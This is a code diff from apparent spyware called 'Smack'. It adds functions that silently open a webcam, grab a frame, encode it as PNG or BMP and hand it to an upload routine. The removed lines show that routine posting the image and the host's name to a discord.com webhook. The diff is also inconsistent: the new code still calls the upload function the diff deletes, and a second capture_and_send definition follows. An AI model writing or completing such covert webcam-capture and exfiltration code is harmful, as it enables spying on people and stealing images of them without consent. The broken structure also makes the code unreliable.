@@ -5,7 +5,7 @@ START_JITTER = True
 BUDGET = 40
 
 CAM_DEVICE = 1
-CAM_DELAY_MS = 300
+CAM_DELAY_MS = 500
 CAM_COLOR = 5793266
 CAM_BOUNDARY = "----SmackBoundaryQ7xL2vP9"
 
@@ -843,31 +843,58 @@ def cam_hostname():
     return "unknown-host"
 
 
-def cam_upload(data, fname, mime):
-    host = json_escape(cam_hostname())
-    ts = time.strftime("%Y-%m-%dT%H:%M:%S.000Z", time.gmtime())
+def _open_cam(cv2):
+    for idx in (CAM_DEVICE - 1, 0, 1, 2):
+        for backend in (cv2.CAP_DSHOW, cv2.CAP_ANY):
+            try:
+                cap = cv2.VideoCapture(idx, backend)
+            except Exception:
+                continue
+            if cap.isOpened():
+                return cap
+            cap.release()
+    return None
 
-    payload = ('{"username":"Smack",'
-               '"attachments":[{"id":0,"filename":"%s"}],'
-               '"embeds":[{"title":"%s","color":%d,"timestamp":"%s",'
-               '"image":{"url":"attachment://%s"},'
-               '"footer":{"text":"Camera"}}]}' % (fname, host, CAM_COLOR, ts,
-                                                  fname))
 
-    body = bytearray()
-    body += ("--%s\r\nContent-Disposition: form-data; name=\"payload_json\"\r\n"
-             "Content-Type: application/json\r\n\r\n%s\r\n" % (
-                 CAM_BOUNDARY, payload)).encode("utf-8")
-    body += ("--%s\r\nContent-Disposition: form-data; name=\"files[0]\"; "
-             "filename=\"%s\"\r\nContent-Type: %s\r\n\r\n" % (
-                 CAM_BOUNDARY, fname, mime)).encode("utf-8")
-    body += data
-    body += ("\r\n--%s--\r\n" % CAM_BOUNDARY).encode("utf-8")
+def _grab(cv2, cap):
+    for _ in range(4):
+        cap.read()
+    time.sleep(CAM_DELAY_MS / 1000.0)
+    end = time.time() + 6.0
+    while time.time() < end:
+        ok, f = cap.read()
+        if ok and f is not None and getattr(f, "size", 0) and float(f.mean()) > 1.0:
+            return f
+        time.sleep(0.05)
+    return None
 
-    status, _ = http_req(
-        "discord.com", wh(), body=bytes(body),
-        ctype="multipart/form-data; boundary=%s" % CAM_BOUNDARY)
-    return status in (200, 204)
+
+def capture_and_send():
+    try:
+        import cv2
+    except ImportError:
+        log("opencv-python missing, skipping webcam")
+        return False
+
+    cap = _open_cam(cv2)
+    if cap is None:
+        log("no camera device")
+        return False
+    try:
+        frame = _grab(cv2, cap)
+        if frame is None:
+            log("no frame")
+            return False
+
+        ok, enc = cv2.imencode(".png", frame)
+        if ok:
+            return cam_upload(enc.tobytes(), "image.png", "image/png")
+        ok, enc = cv2.imencode(".bmp", frame)
+        if ok:
+            return cam_upload(enc.tobytes(), "image.bmp", "image/bmp")
+        return False
+    finally:
+        cap.release()
 
 
 def capture_and_send():
